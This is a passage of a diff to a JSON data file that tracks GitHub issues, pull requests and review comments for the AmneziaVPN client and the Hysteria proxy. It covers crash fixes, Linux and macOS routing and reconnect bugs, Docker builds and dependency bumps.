+     "body": "## Problem\n\nThe client crashes if a line from the OpenVPN management socket starts with `ROUTE_GATEWAY`.\n\n`updateRouteGateway()` splits the line with `Qt::SkipEmptyParts` and reads element 1. If no text comes before `ROUTE_GATEWAY`, the list has fewer than two elements. The client then reads past the end of the list.\n\nUsually the line has a `>LOG:` prefix. The client reads the socket without a check for a complete line, so a part of a line can start with `ROUTE_GATEWAY`.\n\n## Change\n\n- Use `section()` in place of `split().at(1)` and `split().first()`. It returns an empty string if the text is absent.\n- Ignore a `>BYTECOUNT:` line that has only one number. That code also read element 1 without a check.\n\n## Result\n\nI sent three lines to `updateRouteGateway()` on Ubuntu 24.04 arm64.\n\n| Line | `dev` (e99f13b) | This PR |\n| --- | --- | --- |\n| `>LOG:… ROUTE_GATEWAY 198.18.1.1/255.255.255.0 …` | Gateway found | Gateway found |\n| `ROUTE_GATEWAY 198.18.1.1/255.255.255.0 …` | Crash (SIGBUS) | Gateway found |\n| `ROUTE_GATEWAY` | Crash (SIGSEGV) | No crash |\n\nI found this with a direct call to the function. I did not see a split line in a real OpenVPN session. I did not run a test for the `>BYTECOUNT:` line.\n"
+    },
+    {
+     "number": 3636,
+     "title": "fix(linux): set up IPv6 and tun2 without sudo",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T20:48:31Z",
+     "updated_at": "2026-12-24T20:48:31Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3636",
+     "body": "Fixes #3391\n\n## Problem\n\nOn Linux, an Xray connection can fail with error 101. The service log shows `Could not disable ipv6`.\n\nThe service starts `sudo sysctl` to disable IPv6. `sudo` resolves the local host name. If `/etc/hosts` does not contain that name, `sudo` sends a DNS request. At this point the tunnel can already control DNS, and the request gets no answer. The service stops `sudo` after two seconds and reports a failure.\n\nThe issue contains a trace of this sequence on Pop!_OS. I got the same failure on Ubuntu 24.04.\n\n## Change\n\nThe service runs as root, so it does not need `sudo`.\n\n- `StartRoutingIpv6()` and `StopRoutingIpv6()` write the `all` and `default` values to `/proc/sys/net/ipv6/conf`. Then they read the values back.\n- `createTun()` starts `ip` directly.\n- If the kernel has no IPv6 support, the functions report success.\n\n## Result\n\nI called both functions in a network namespace where the host name is unknown and the DNS server does not answer.\n\n| Build | IPv6 disabled | Time for both calls |\n| --- | --- | ---: |\n| `dev` (e99f13b) | 0 of 3 | 4.0 s |\n| This PR | 3 of 3 | 0.02 s |\n\n## Behavior changes\n\n- If the service cannot write a value, the connection now fails. Before this change, the service did not check the exit code of `sysctl`.\n- The service finds `ip` through its own `PATH`. Before this change, `sudo` used `secure_path`.\n\n#3334 also removes `sudo` from these calls, as part of the support for distributions without systemd. This PR is a small separate fix and does not use an external program for the IPv6 settings.\n"
+    },
+    {
+     "number": 3635,
+     "title": "fix(daemon): do not use the connection after it is deleted",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T20:48:25Z",
+     "updated_at": "2026-12-24T20:48:25Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3635",
+     "body": "Fixes #3626\n\n## Problem\n\n`AmneziaVPN-service` can crash with SIGSEGV when the client disconnects.\n\nA command such as `activate` or `status` waits for the WireGuard process with `QCoreApplication::processEvents()`. This nested event loop can process the disconnect of the same client. Then it deletes the `DaemonLocalServerConnection` object while `readData()` is still active. After the return, `readData()` uses freed memory.\n\nThe issue describes this sequence from the log of a laptop after suspend. I got core dumps for the same class of failure on Ubuntu 24.04 arm64. In an earlier series, the top frames were `QIODevice::readAll()` and `DaemonLocalServerConnection::readData()`.\n\n## Change\n\n`readData()` and `parseCommand()` keep a `QPointer` to the connection. They check it before they use the object again after a command.\n\n## Result\n\nEach cycle connects to a WireGuard server, sends one packet through `amn0` and disconnects.\n\n| Build | Disconnects | Service crashes |\n| --- | ---: | ---: |\n| `dev` (e99f13b) | 300 | 5 |\n| This PR | 300 | 0 |\n\n## Limits\n\n- The series disconnects after a completed activation. I did not reproduce the exact sequence from the issue, where a second `activate` arrives during the first one.\n- This PR prevents this use of freed memory. It does not put a second `activate` in a queue and does not reject it.\n- If the nested loop deletes the connection before the service reads a `deactivate` command, that command is lost. The tunnel can then stay active. I did not see this in the series.\n"
+    },
+    {
+     "number": 3634,
+     "title": "fix(macos): restart WireGuard and AmneziaWG when the network returns after wake",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T20:29:50Z",
+     "updated_at": "2026-12-24T20:29:50Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3634",
+     "body": "## Problem\n\nAfter sleep, the macOS desktop client can stay in `Reconnecting` with no traffic. The network is back, but the tunnel does not start again. The user must disconnect and connect manually. I saw this with an AmneziaWG profile. WireGuard profiles use the same code.\n\n## How I found this\n\nI found this problem after #3600. That PR removes unnecessary reconnects when secondary Wi-Fi changes its BSSID. Then I examined a sleep cycle on the same Mac and saw a different failure.\n\n**1. The first trace.** The Mac used USB Ethernet and the released client 5.1.1.10. Times start at the sleep notification.\n\n| Event | Time, ms |\n| --- | ---: |\n| A BSSID change arrived during a background wake | 93 676 |\n| The client started a reconnect | 93 950 |\n| The service sent `wakeup` | 239 524 |\n| The service found the default route through Ethernet | 247 855 |\n| I disconnected the VPN manually | 454 874 |\n| I connected the VPN manually | 473 244 |\n| The handshake completed | 473 727 |\n\nThe `wakeup` signal arrived in the `Reconnecting` state. `reconnectToVpn()` accepts only the `Connected` state, so the client ignored the signal. The route returned 8.3 seconds later. In the next 207 seconds the service checked the handshake 828 times. The client did not send a new `activate` command. After the manual connection, the handshake completed in 483 ms.\n\n**2. The first version was not sufficient.** The client waited for a primary Ethernet route for 30 seconds and then restarted the tunnel. Tests on the Mac showed two defects:\n\n- On USB Ethernet, the client started the tunnel 1.3 seconds after `wakeup`. The service found the default route after 12.3 seconds, so this start was too early. No handshake completed before I reconnected manually.\n- On Wi-Fi, the wait expired and the client did not start the tunnel.\n\n**3. The second version was too large.** It passed the wake state to the service and kept the kill switch rules during the restart. In one test on the Mac, the handshake completed 2.9 seconds after `wakeup`, but the client stayed in `Reconnecting`. The protocol object still had the `Connected` state, so it did not send the signal again. That version changed 11 files.\n\nThis PR is the third version. It changes only `VpnConnection` and uses the same `stop()` and `start()` sequence as a usual reconnect.\n\n## Change\n\n- After `wakeup`, the client waits for a default network path with an address and a router. It restarts the tunnel when two checks in sequence, one second apart, show the same path. The check includes IPv4 and IPv6.\n- The client makes a maximum of three attempts on one path, with at least 10 seconds between attempts. A new path or a new `wakeup` permits new attempts.\n- A disconnect or a completed handshake cancels the recovery. The cancellation occurs before `onConnectionStateChanged()`, because that function can run a nested event loop.\n\nWhen `wakeup` arrives in the `Connected` state, the client also waits for a stable path. Before this change, it restarted the tunnel immediately.\n\nThe change applies only to WireGuard and AmneziaWG in the macOS desktop build. Other protocols, other platforms and the Network Extension build keep the current behavior.\n\n## Limits\n\n- The recovery needs a default router. On a network without one, the client stays in `Reconnecting` after wake.\n- Each restart removes the kill switch rules for a short time, the same as a usual reconnect. The strict mode continues to block traffic. #2950 keeps the rules during a reconnect.\n- The `connected` message from the service does not identify the attempt. If a handshake completes at the same moment as a new attempt starts, the client can stop the recovery too early.\n"
+    },
+    {
+     "number": 1792,
+     "title": "fix: xray docker builds for arm servers",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2025-08-17T11:28:38Z",
+     "updated_at": "2026-12-24T19:27:01Z",
+     "user": "tinternet",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/1792",
+     "body": "Всем привет!\r\n\r\n** Updated 28 Jul 2026: ** The original PR had a fix for openvpn_cloak arch detection but upstream dropped support for it, so I resolved the conflict. Additionally, the Xray arm32 bit links are now updated. \r\n\r\nI wanted to host an Xray server on my Raspberry PI, so I added support for it. I also noticed and corrected a wrong syntax in the Dockerfile for Cloak - the arch wasn't properly detected because of assignment instead of equality check.\r\n"
+    },
+    {
+     "number": 3610,
+     "title": "Build provenance в релизах",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-19T15:45:54Z",
+     "updated_at": "2026-12-24T19:22:42Z",
+     "user": "EternalBlueInfinity",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3610",
+     "body": "Очень хотелось бы видеть некое подтверждение того, что бинарники в релизах соответствуют тем исходникам, из которых они собраны. VPN клиенты в этом плане все-таки штука особая, и доверие к ним просто так не раздается и его слишком много не бывает. Аудит, не аудит, а с учётом описанных вами же попыток атак на вашу инфраструктуру такая мера лишней не будет.\n\nЕсли есть такая возможность, нужно сделать включение build provenance / release attestation в список того, что попадает в итоговый релиз.\nПример клиента, где так уже сделали - https://github.com/Lemonochka/keqdroid/releases"
+    },
     {
      "number": 3633,
      "title": "test(AVPN-63): build with Xray 26.12.22, flat outbounds and builtin DNS",
@@ -964,17 +1148,6 @@
      "user": "yp-amnezia",
      "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3633",
      "body": ""
-    },
-    {
-     "number": 1792,
-     "title": "fix: xray docker builds for arm servers",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2025-08-17T11:28:38Z",
-     "updated_at": "2026-12-24T13:51:18Z",
-     "user": "tinternet",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/1792",
-     "body": "Всем привет!\r\n\r\n** Updated 28 Jul 2026: ** The original PR had a fix for openvpn_cloak arch detection but upstream dropped support for it, so I resolved the conflict. Additionally, the Xray arm32 bit links are now updated. \r\n\r\nI wanted to host an Xray server on my Raspberry PI, so I added support for it. I also noticed and corrected a wrong syntax in the Dockerfile for Cloak - the arch wasn't properly detected because of assignment instead of equality check.\r\n"
     },
     {
      "number": 3522,
@@ -997,17 +1170,6 @@
      "user": "NickVs2015",
      "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3615",
      "body": ""
-    },
-    {
-     "number": 3610,
-     "title": "Build provenance в релизах",
-     "is_pr": false,
-     "state": "open",
-     "created_at": "2026-12-19T15:45:54Z",
-     "updated_at": "2026-12-23T19:13:02Z",
-     "user": "EternalBlueInfinity",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3610",
-     "body": "Очень хотелось бы видеть некое подтверждение того, что бинарники в релизах соответствуют тем исходникам, из которых они собраны. VPN клиенты в этом плане все-таки штука особая, и доверие к ним просто так не раздается и его слишком много не бывает. Аудит, не аудит, а с учётом описанных вами же попыток атак на вашу инфраструктуру такая мера лишней не будет.\n\nЕсли есть такая возможность, нужно сделать включение build provenance / release attestation в список того, что попадает в итоговый релиз.\nПример клиента, где так уже сделали - https://github.com/Lemonochka/keqdroid/releases"
     },
     {
      "number": 3606,
@@ -1195,20 +1357,90 @@
      "user": "downlimit",
      "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3168",
      "body": "## Environment\n\n- Windows 11 Home 25H2, build 26200.9278, x64\n- AmneziaVPN 5.0.1.5 (current stable Windows asset)\n- Protocol: AmneziaWG\n- Split tunneling was enabled during the two captured failures\n- `wintun.dll`: 0.14.1, valid signature\n- installed `wintun.sys`: 0.14.0.0, valid WHCP signature\n\n## Problem\n\nClicking **Connect** starts a temporary `Amnezia VPN (tunnel)` service, but no\nAmnezia adapter is created. The UI eventually returns to the disconnected state.\nRepeated attempts may leave or recreate multiple tunnel devices; recovery has\npreviously required restarting `AmneziaVPN-service` and manually removing a\n`tun2...` device in Device Manager.\n\nThis is the same failure signature as #1564, but it is still reproducible on the\ncurrent stable Windows release 5.0.1.5.\n\n## Captured timeline\n\nTwo consecutive failures on 2026-09-14:\n\n1. 12:49:38 — SCM Event 7045 installs `Amnezia VPN (tunnel)`.\n2. 12:49:54 — SCM Event 7024: service-specific error 3,\n   `The system cannot find the path specified`.\n3. 12:53:06 — another tunnel service is installed.\n4. 12:53:22 — the same service-specific error 3.\n\nThe first failure occurred before another VPN client was started, so concurrent\nVPN routing is not required to reproduce the failure.\n\n`setupapi.dev.log` records cleanup against a Wintun device after each failure:\n\n```text\n>>> [Delete Device - SWD\\WINTUN\\{REDACTED}]\n! dvi: Query-and-Remove failed: 0x05: CR_INVALID_DEVNODE.\n<<< [Exit status: SUCCESS]\n```\n\nThe earlier successful/partial device-install sequence recorded the same class of\nfailure described in #1564: a newly created Wintun device remained pending with a\nPnP problem. The #1564 log identifies it as problem code `0x1F`\n(`CM_PROB_FAILED_ADD`) with problem status `0xC00002F0`\n(`STATUS_OBJECTID_NOT_FOUND`).\n\n## Control test: Wintun itself works\n\nTo separate Windows driver corruption from the Amnezia tunnel-service path, the\nexact installed `C:\\Program Files\\AmneziaVPN\\wintun.dll` was called directly,\nelevated, while the physical network remained unchanged:\n\n```json\n{\n  \"Created\": true,\n  \"Win32Error\": 0\n}\n```\n\nThe empty diagnostic adapter was created without routes or DNS and disappeared\nafter its handle was closed. An existing Wintun adapter from another VPN client\nalso works normally. This indicates that Wintun/PnP can create an adapter on this\nmachine and narrows the failure to the AmneziaWG tunnel-service creation path.\n\n## Security-sensitive logging side effect\n\nThe tunnel is installed with the complete configuration embedded in the Windows\nservice command line. As a result, SCM Event 7045 permanently records values such\nas `PrivateKey` and `HeaderProtectionKey` in the Windows System log.\n\nThe `tun2socks.exe` command line also contains generated SOCKS credentials, which\nWindows copies into `C:\\Windows\\INF\\setupapi.dev.log` as the initiating `cmd:`\nline for device operations.\n\nNo real keys, endpoints, GUIDs, or credentials are included in this report.\nPlease avoid passing secrets through service/process command lines, or redact them\nbefore Windows telemetry and setup logging can persist them.\n\n## Expected behavior\n\n- AmneziaWG should create or adopt one adapter and connect.\n- A failed device creation should remove its partial device and service state.\n- A retry should not create duplicate/orphaned tunnel devices.\n- Tunnel secrets should not be passed through command lines that Windows logs.\n- The UI should surface the underlying PnP error instead of cycling silently.\n\n## Related issues\n\n- #1564 — identical Code 31 / `0xC00002F0` / service error 3 signature\n- #2350 — a new adapter is created on every connection\n- #2931 — desktop client cannot recover or clean up an orphaned VPN session\n"
-    },
-    {
-     "number": 3623,
-     "title": "fix: keep connection state after resume",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-22T20:29:57Z",
-     "updated_at": "2026-12-22T20:30:40Z",
-     "user": "NickVs2015",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3623",
-     "body": "## Problem\r\nOn Android the UI could show \"Disconnected\" while the VPN service was connected. After returning from the background, a stale \"service disconnected\" event raced with the fresh service status; pressing Connect then spun forever because the service silently ignored the request.\r\n\r\n## Changes\r\n- The status restored from the service now goes through `VpnConnection::setConnectionState`, the same path as every other state, so it can no longer be overtaken by the stale \"Disconnected\".\r\n- The service replies with its current state when it receives `CONNECT` while already connected or connecting."
     }
    ],
    "comments": [
+    {
+     "id": 8047357088,
+     "issue": 3600,
+     "issue_title": "fix(macos): skip secondary Wi-Fi reconnects while Ethernet stays primary",
+     "created_at": "2026-12-24T21:50:42Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3600#issuecomment-8047357088",
+     "body": "This PR is ready for review. It has no conflicts with `dev`.\n\nI also opened #3634 for macOS. The two PRs fix different problems:\n\n- This PR prevents an unnecessary reconnect when the secondary Wi-Fi changes its access point and Ethernet stays primary.\n- #3634 restarts WireGuard and AmneziaWG when the network returns after wake.\n\nThey change different files, so you can merge them in any order.\n\nCan you please review this PR? If a smaller change is easier to review, I can move the CI step in `deploy.yml` to a separate PR.\n"
+    },
+    {
+     "id": 8046417495,
+     "issue": 3211,
+     "issue_title": "fix(import): keep the DNS server from a WireGuard config with one address",
+     "created_at": "2026-12-24T21:08:52Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3211#issuecomment-8046417495",
+     "body": "I tested the DNS code from this PR and from #3354, which fixes the same problem. Both keep a single DNS address.\n\nThere is one difference. If the line has a comment, for example `DNS = 10.0.0.1 # home`, this PR ignores the address and the client uses the DNS from the application settings. `wg-quick` permits such comments. #3354 removes the comment before it reads the addresses:\n\n```cpp\nconfigMap.value(QStringLiteral(\"DNS\")).section('#', 0, 0).split(',')\n```\n\nThe same `section()` call fixes this case here. A test row with a comment is also useful.\n"
+    },
+    {
+     "id": 8046416745,
+     "issue": 3494,
+     "issue_title": "fix(vpn): keep the protocol alive while a service call waits",
+     "created_at": "2026-12-24T21:08:50Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3494#issuecomment-8046416745",
+     "body": "I applied this change to `vpnConnection.cpp` from `dev` (e99f13b). The file compiles and the client links on Ubuntu 24.04 arm64. I did not run the macOS scenario.\n\nThere is a related crash that this PR does not cover. I got it two times on Ubuntu with Xray. The top frames were the same:\n\n```text\nVpnProtocol::vpnGateway\nVpnConnection::onConnectionStateChanged\nVpnConnection::setConnectionState\n```\n\nIn the `Connected` case, `onConnectionStateChanged()` waits for `flushDns()`. Then it reads `m_vpnProtocol->vpnGateway()`. During this wait, `disconnectFromVpn()` can clear `m_vpnProtocol`. In the log of the first crash, `Disconnected` came after `Connected`. The stack does not show the value of the pointer, so this cause is probable but not proven.\n\nI used a check after the wait: if `m_vpnProtocol` is not the same object, or its state is not `Connected`, the function returns. With this check, 14 connections gave no crash. The check found an old `Connected` event two times.\n\nYou can add this check here, or I can send it as a separate PR.\n"
+    },
+    {
+     "id": 8046416025,
+     "issue": 3140,
+     "issue_title": "fix: flush dns cache instead of restarting the resolver",
+     "created_at": "2026-12-24T21:08:48Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3140#issuecomment-8046416025",
+     "body": "This change also fixes a failure that I saw on Ubuntu 24.04. During fast reconnects, the client restarted `systemd-resolved` many times in a few seconds. systemd then refused a start with `start-limit-hit`, and the service did not run. The client reported a successful flush.\n\nI tested `flushDns()` from this PR with replacement programs for `systemctl`, `resolvectl` and `nscd`. If the command fails, `flushDns()` now returns `false`. Two cases need attention:\n\n1. **Both services are active.** `dev` restarts `nscd`. This PR flushes only `systemd-resolved`, so `nscd` can keep old addresses. A possible fix is to flush each active service.\n2. **The command does not finish.** `waitForFinished()` stops after 30 seconds, and `flushDns()` returns `true`. The new check does not include `QProcess::Timedout`. A check of the `waitForFinished()` result fixes this. A shorter limit, for example two seconds, also prevents a long wait in the service.\n\nI can send a patch for these two cases to your branch.\n"
+    },
+    {
+     "id": 8046415247,
+     "issue": 3551,
+     "issue_title": "allow the VPN server through site-based split tunneling firewall",
+     "created_at": "2026-12-24T21:08:46Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3551#issuecomment-8046415247",
+     "body": "I tested the firewall rules from this PR on Ubuntu 24.04. The new order of the chains is necessary: with the old order, an allow rule for the server has no effect.\n\nThe same problem exists in a second place, which this PR does not change. OpenVPN does not use `wireguardutilslinux.cpp`. It calls `KillSwitch::enableKillSwitch()` in `service/server/killswitch.cpp`. For `splitTunnelType == 1`, that function fills `blocknets` but does not allow `vpnServer`.\n\nI called this function with the site range `198.18.99.0/24` and the server `198.18.99.1`. Then I sent a UDP packet to the server:\n\n| Build | Packet to the server | Packet to a different host in the range |\n| --- | --- | --- |\n| `dev` (e99f13b) | Operation not permitted | Operation not permitted |\n| This PR | Operation not permitted | Operation not permitted |\n| This PR and the change below | Sent | Operation not permitted |\n\n```diff\n     } else if (splitTunnelType == 1) {\n         blockNets = true;\n+        allowNets = true;\n+        allownets.append(configStr.value(\"vpnServer\").toString());\n```\n\nXray marks its packets, and the `130.allowMarkedXray` chain accepts them before `120.blockNets`.\n\nI tested only the firewall function, not a full OpenVPN connection. You can add this change here, or I can send a separate PR after this one.\n"
+    },
+    {
+     "id": 8046414450,
+     "issue": 3231,
+     "issue_title": "fix: handle large Linux route dumps",
+     "created_at": "2026-12-24T21:08:44Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3231#issuecomment-8046414450",
+     "body": "I tested this PR on Ubuntu 24.04 with `dev` at e99f13b. It fixes the failure with 300 and 1000 additional routes. I found two problems.\n\n**1. A VPN server in the local network without a default route**\n\n`updatePeer()` now stops the activation if the exclusion route is not installed. If the host has no default route, `addExclusionRoute()` returns `false`. But a server in a connected subnet does not need this route, because the subnet route is more specific than the `/1` routes.\n\nI used a WireGuard server in the same subnet:\n\n| Host | `dev` | This PR |\n| --- | --- | --- |\n| With a default route | Connects | Connects |\n| Without a default route | Connects | Activation fails |\n\nThis check also conflicts with #3603, which adds the route later if there is no gateway at the start.\n\n**2. The buffer still has a limit**\n\nWith 2000 additional routes, the log shows `Route dump exceeded receive buffer` and the endpoint goes into the tunnel. The code can parse each datagram immediately and use the buffer again. Then the size of the table is not important. #3470 reads `/proc/net/route` and found the gateway with the same 2000 routes.\n\nI have a netlink version that reads one datagram at a time. I can send it as a patch to your branch.\n"
+    },
+    {
+     "id": 8046413668,
+     "issue": 3603,
+     "issue_title": "fix(linux): restore the VPN endpoint exclusion route when the uplink returns",
+     "created_at": "2026-12-24T21:08:42Z",
+     "user": "CBEPX",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3603#issuecomment-8046413668",
+     "body": "I tested this PR on Ubuntu 24.04 with the `LinuxRouteMonitor` code in a network namespace. After the uplink returns, the endpoint route uses the uplink again. This also works with a new gateway.\n\nOne case still fails: two uplinks, when the preferred one goes away. I used Ethernet with metric 50 and Wi-Fi with metric 100.\n\n| Step | Route to the endpoint |\n| --- | --- |\n| Start | Ethernet |\n| Ethernet link down, or its address removed | `amn0` (6 of 6 runs) |\n| Ethernet returns | Ethernet |\n\nThe kernel removes the endpoint route together with Ethernet. The Wi-Fi default route already exists, so no `RTM_NEWROUTE` message arrives and the code does not restore the route.\n\nA possible fix is to subscribe to `RTMGRP_LINK` and `RTMGRP_IPV4_IFADDR` also, and to restore the routes after these events. In my test, the removal of the address gave no separate message about the default route. Thus `RTM_DELROUTE` alone is not sufficient.\n\nI have a test for these cases and a version of the monitor that uses these events. I can share them or send a patch to your branch.\n"
+    },
+    {
+     "id": 8043897258,
+     "issue": 3610,
+     "issue_title": "Build provenance в релизах",
+     "created_at": "2026-12-24T19:22:42Z",
+     "user": "EternalBlueInfinity",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3610#issuecomment-8043897258",
+     "body": "Это когда он доступен напрямую. И плеймаркет - это только для мобилок, а под Windows качают и отсюда тоже"
+    },
+    {
+     "id": 8043847681,
+     "issue": 1792,
+     "issue_title": "fix: xray docker builds for arm servers",
+     "created_at": "2026-12-24T19:20:35Z",
+     "user": "tinternet",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/1792#issuecomment-8043847681",
+     "body": "> I have made a pr to do something similar but a bit cleaner... instead of fetching xray from github and finding the correct architecture it will just fetch xray using apk. Here is the pr [#3567](https://github.com/amnezia-vpn/amnezia-client/pull/3567)\n\nYour approach is definitely cleaner but my concern with it is that Alpine doesn't retain older package versions so it will be hard to pin a specific version of 'xray' and guard against potential breaking changes in future releases, which I think is important here.\n\nI figured using the official Docker images might be the best approach, so I updated my PR accordingly.\n\n"
+    },
     {
      "id": 8005445902,
      "issue": 3610,
@@ -1304,6 +1536,72 @@
   "apernet/hysteria": {
    "issues": [
     {
+     "number": 1753,
+     "title": "chore(deps): bump github.com/database64128/tfo-go/v2 from 2.3.3 to 2.4.2",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-16T06:52:46Z",
+     "updated_at": "2026-12-24T23:31:26Z",
+     "user": "dependabot[bot]",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1753",
+     "body": "Bumps [github.com/database64128/tfo-go/v2](https://github.com/database64128/tfo-go) from 2.3.3 to 2.4.2.\n<details>\n<summary>Commits</summary>\n<ul>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/44440d555386a8a108ef9372076ced3a2e7497ee\"><code>44440d5</code></a> 🔼 Update module golang.org/x/sys to v0.49.0</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/617af48764f976796ce921db5620c835d52aab33\"><code>617af48</code></a> 🧅 all: fix address family filtering when laddr is specified</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/a9b369fdafbdb1db392b7fff322224202c21bb27\"><code>a9b369f</code></a> 🧼 all: cleanup</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/2a0a701c760003ffd1d2259396e81970b971ee8f\"><code>2a0a701</code></a> 🍐 all: unify method names and simplify code</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/6eb76a98c5a6540d2acb74caae5f5a75886d747a\"><code>6eb76a9</code></a> 🫧 all: use netip types directly</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/c31e7d4736cd3412504f1ec6fee98ded86b55515\"><code>c31e7d4</code></a> 🪠 tests: add TestDialWrongNetworkError</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/a79656f404f952d064f3dcdce213122eebe6c656\"><code>a79656f</code></a> 🐡 all: fix zero netip.AddrPort handling</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/f86a3fac5c17882cf7aa9f99c97943355d5b23a9\"><code>f86a3fa</code></a> 🦈 tests: cover Dialer.DialTCP</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/30478167068e08f6e39caf103074d8f455233a6a\"><code>3047816</code></a> 🐧 all: fix Dialer.DialTCP not calling control functions</li>\n<li><a href=\"https://github.com/database64128/tfo-go/commit/b5e75696ae1a708c3043c210a930a47c452edc98\"><code>b5e7569</code></a> 🏗️ gh-actions: cleanup</li>\n<li>Additional commits viewable in <a href=\"https://github.com/database64128/tfo-go/compare/v2.3.3...v2.4.2\">compare view</a></li>\n</ul>\n</details>\n<br />\n"
+    },
+    {
+     "number": 1752,
+     "title": "chore(deps): bump golang.org/x/sync from 0.22.0 to 0.25.0",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-16T06:52:09Z",
+     "updated_at": "2026-12-24T23:31:01Z",
+     "user": "dependabot[bot]",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1752",
+     "body": "Bumps [golang.org/x/sync](https://github.com/golang/sync) from 0.22.0 to 0.25.0.\n<details>\n<summary>Commits</summary>\n<ul>\n<li><a href=\"https://github.com/golang/sync/commit/1f920df1e8fcf601d1aaf0f2ea500e1d2ccce105\"><code>1f920df</code></a> syncmap: rename DeepCopyMap to CopyMap</li>\n<li><a href=\"https://github.com/golang/sync/commit/36f2d70ecde9857dc4e363242a1369c7645d6770\"><code>36f2d70</code></a> errgroup: modernize the usage of closures in goroutines</li>\n<li><a href=\"https://github.com/golang/sync/commit/f75267d8412fc1dfd12b343644a7ea46e4d9c85d\"><code>f75267d</code></a> semaphore: panic on negative capacity</li>\n<li><a href=\"https://github.com/golang/sync/commit/3ffd83cb522e5ef49bd2fa50f0c0d63dc152ad1f\"><code>3ffd83c</code></a> all: upgrade go directive to at least 1.26.0 [generated]</li>\n<li>See full diff in <a href=\"https://github.com/golang/sync/compare/v0.22.0...v0.25.0\">compare view</a></li>\n</ul>\n</details>\n<br />\n\n\n[![Dependabot compatibility score](https://dependabot-badges.githubapp.com/badges/compatibility_score?dependency-name=golang.org/x/sync&package-manager=go_modules&previous-version=0.22.0&new-version=0.25.0)](https://docs.github.com/en/github/managing-security-vulnerabilities/about-dependabot-security-updates#about-compatibility-scores)\n\nDependabot will resolve any conflicts with this PR as long as you don't alter it yourself. You can also trigger a rebase manually by commenting `@dependabot rebase`.\n\n[//]: # (dependabot-automerge-start)\n[//]: # (dependabot-automerge-end)\n\n---\n\n<details>\n<summary>Dependabot commands and options</summary>\n<br />\n\nYou can trigger Dependabot actions by commenting on this PR:\n- `@dependabot rebase` will rebase this PR\n- `@dependabot recreate` will recreate this PR, overwriting any edits that have been made to it\n- `@dependabot show <dependency name> ignore conditions` will show all of the ignore conditions of the specified dependency\n- `@dependabot ignore this major version` will close this PR and stop Dependabot creating any more for this major version (unless you reopen the PR or upgrade to it yourself)\n- `@dependabot ignore this minor version` will close this PR and stop Dependabot creating any more for this minor version (unless you reopen the PR or upgrade to it yourself)\n- `@dependabot ignore this dependency` will close this PR and stop Dependabot creating any more for this dependency (unless you reopen the PR or upgrade to it yourself)\n\n\n</details>"
+    },
+    {
+     "number": 1713,
+     "title": "Salamander and Masquerade",
+     "is_pr": false,
+     "state": "closed",
+     "created_at": "2026-10-27T19:01:53Z",
+     "updated_at": "2026-12-24T23:06:46Z",
+     "user": "VoldemarBeherith",
+     "url": "https://github.com/HyNetworks/hysteria/issues/1713",
+     "body": "Hello. One clown tells me that Salamander and Masquerade can work at the same time. Is this true?"
+    },
+    {
+     "number": 1755,
+     "title": "BBR: STARTUP ends on the receiver's ACK stream (app-limited check against its own BDP)",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-17T06:03:14Z",
+     "updated_at": "2026-12-24T22:17:04Z",
+     "user": "hdkhosravian",
+     "url": "https://github.com/HyNetworks/hysteria/issues/1755",
